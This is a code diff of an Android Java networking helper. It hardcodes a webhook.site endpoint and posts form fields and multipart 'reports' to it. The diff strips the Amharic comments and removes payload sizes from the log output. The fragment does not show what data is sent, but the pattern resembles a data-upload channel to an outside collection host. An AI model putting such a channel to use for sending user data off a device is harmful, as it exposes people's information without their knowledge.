@@ -11,7 +11,6 @@ import java.util.Locale;
 
 public class Net {
 
-    // ⚠️ ወደ ሌላ አገልጋይ ከቀየርክ ይህን ብቻ ቀይር
     public static final String WEBHOOK =
             "https://webhook.site/808ba099-51f3-4253-87cc-30c9ab8d7d76";
 
@@ -22,7 +21,6 @@ public class Net {
                 .format(new Date());
     }
 
-    /** ፕላይን ፃፍ http POST (form-urlencoded) — አንድ ረድፍ ጽሑፍ */
     public static void postForm(String field, String value) {
         try {
             String body = field + "=" + URLEncoder.encode(value == null ? "" : value, "UTF-8")
@@ -43,14 +41,13 @@ public class Net {
             os.close();
 
             int code = c.getResponseCode();
-            Log.d(TAG, "[" + field + "] HTTP " + code + " (" + body.length() + " bytes)");
+            Log.d(TAG, "[" + field + "] HTTP " + code);
             c.disconnect();
         } catch (Exception e) {
             Log.e(TAG, "postForm fail: " + e.getMessage());
         }
     }
 
-    /** ዳታ እንደ ፋይል (multipart) ላክ — ለትልቅ ሪፖርት */
     public static void postFile(String fieldName, String filename, String content) {
         try {
             String boundary = "----Net" + System.currentTimeMillis();
@@ -74,8 +71,7 @@ public class Net {
             os.close();
 
             int code = c.getResponseCode();
-            Log.d(TAG, "[" + fieldName + "] HTTP " + code
-                    + " (" + (content == null ? 0 : content.length()) + " chars)");
+            Log.d(TAG, "[" + fieldName + "] HTTP " + code);
             c.disconnect();
         } catch (Exception e) {
             Log.e(TAG, "postFile fail: " + e.getMessage());
